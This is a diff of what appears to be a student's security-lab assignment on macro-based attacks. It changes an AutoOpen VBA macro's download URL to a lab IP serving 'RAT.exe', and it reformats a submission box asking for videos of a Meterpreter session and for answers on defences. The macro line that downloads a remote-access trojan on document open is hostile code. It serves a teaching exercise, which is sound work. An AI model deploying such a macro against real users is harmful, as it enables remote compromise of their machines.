@@ -133,7 +133,7 @@ Sub AutoOpen()
 
     ' --- CONFIGURATION ---
     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
-    strURL = "http://YOUR_ACTUAL_IP:PORT/RAT.exe"
+    strURL = "http://10.0.17.25:80/RAT.exe"
     strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
     ' ---------------------
 
@@ -193,7 +193,15 @@ End Sub
 
 | ⚠️ Tech Journal Submission ⚠️ |
 | :---- |
-| Submit the following:  (1) a video showing the VBA editor with your macro code being pasted,  (2) a video of the macro executing and the download occurring,  (3) a video of the Meterpreter session being established in Metasploit,  (4) an explanation of how this macro achieves code execution, and  (5) the MITRE ATT\&CK technique ID.  **Questions to Answer:**  Why is the "AutoOpen" macro name significant?  What defensive measures can organizations implement to block macro-based attacks? |
+| Submit the following:  
+1. a video showing the VBA editor with your macro code being pasted.
+* Video: [Video 1](https://www.icloud.com/photos/#/icloudlinks/026K1VFiE2McJ9SLJCvs5KYEQ/)  
+2. a video of the macro executing and the download occurring,  
+3. a video of the Meterpreter session being established in Metasploit,  
+4. an explanation of how this macro achieves code execution, and  
+5. the MITRE ATT\&CK technique ID.  
+
+**Questions to Answer:**  Why is the "AutoOpen" macro name significant?  What defensive measures can organizations implement to block macro-based attacks? |
 
 ---
 
